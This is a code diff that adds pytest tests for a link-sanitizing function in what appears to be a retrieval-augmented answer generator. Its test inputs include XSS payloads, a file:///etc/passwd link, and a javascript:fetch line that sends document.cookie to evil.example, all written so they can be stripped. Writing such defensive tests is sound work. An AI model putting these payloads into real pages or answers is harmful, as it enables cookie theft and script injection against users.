@@ -22,6 +22,7 @@ from app.rag.generation import (
     build_request,
     extract_text,
     parse_model_json,
+    sanitize_links,
     validate_answer,
 )
 from app.rag.retrieval import RetrievedChunk
@@ -174,6 +175,53 @@ def test_secrets_in_answers_are_redacted(context):
                                             relationships=f"uses {leaked}"), context)
     assert leaked not in validated.answer and "[REDACTED]" in validated.answer
     assert leaked not in validated.relationships
+
+
+# ------------------------------------------------------------------ link sanitizing
+
+@pytest.mark.parametrize("text, expected", [
+    ("[docs](https://example.com/a?b=1)", "[docs](https://example.com/a?b=1)"),
+    ("[wiki](https://en.wikipedia.org/wiki/Foo_(bar))", "[wiki](https://en.wikipedia.org/wiki/Foo_(bar))"),
+    ("[plain](http://example.com)", "plain"),
+    ("[js](javascript:alert(1))", "js"),
+    ("[js]( JaVaScRiPt:alert(document.cookie) )", "js"),
+    ("[data](data:text/html,<script>alert(1)</script>)", "data"),
+    ("[file](file:///etc/passwd)", "file"),
+    ("[rel](/settings)", "rel"),
+    ("[proto](//evil.example)", "proto"),
+    ("[creds](https://user:pw@evil.example)", "creds"),
+    ("[port](https://example.com:99999)", "port"),
+    ("[empty](https://)", "empty"),
+    ("[nohost](https:example.com)", "nohost"),
+    ("[quote](https://a.example/\"onmouseover=x)", "quote"),
+    ("![img](https://example.com/p.png)", "img"),
+    ("[S1](http://evil.example)", "[S1]"),
+    ("bare http://example.com and https://example.com stay text", "bare http://example.com and https://example.com stay text"),
+    ("Cites [S1] and [S2, S3].", "Cites [S1] and [S2, S3]."),
+    ("`[x](http://in.code)` and [y](http://out)", "`[x](http://in.code)` and y"),
+])
+def test_sanitize_links(text, expected):
+    assert sanitize_links(text) == expected
+
+
+def test_sanitize_links_never_touches_code_blocks():
+    answer = ('Config:\n```python\nURL = "[x](http://internal.example)"  # [y](javascript:z)\n```\n'
+              "~~~\n[a](file:///etc)\n~~~\nSee [docs](http://docs.example).")
+    assert sanitize_links(answer) == answer.replace("[docs](http://docs.example)", "docs")
+
+
+def test_validated_answers_have_only_safe_links(context):
+    validated = validate_answer(ModelAnswer(
+        answer=("Tokens are verified by `verify_token` [S1]; see [RFC](https://www.rfc-editor.org/rfc/rfc7519) "
+                "and [click](javascript:fetch('https://evil.example/?c='+document.cookie)).\n"
+                "```python\nrequests.get(\"http://localhost:8000\")\n```"),
+        citations=[{"source_id": "S1"}], relationships="See [diagram](data:image/svg+xml,<svg/>)."), context)
+    assert "javascript:" not in validated.answer and "evil.example" not in validated.answer
+    assert "[RFC](https://www.rfc-editor.org/rfc/rfc7519)" in validated.answer
+    assert "click" in validated.answer and "[S1]" in validated.answer
+    assert 'requests.get("http://localhost:8000")' in validated.answer
+    assert validated.relationships == "See diagram."
+    assert [c.source_id for c in validated.citations] == ["S1"]
 
 
 # ------------------------------------------------------------------ client
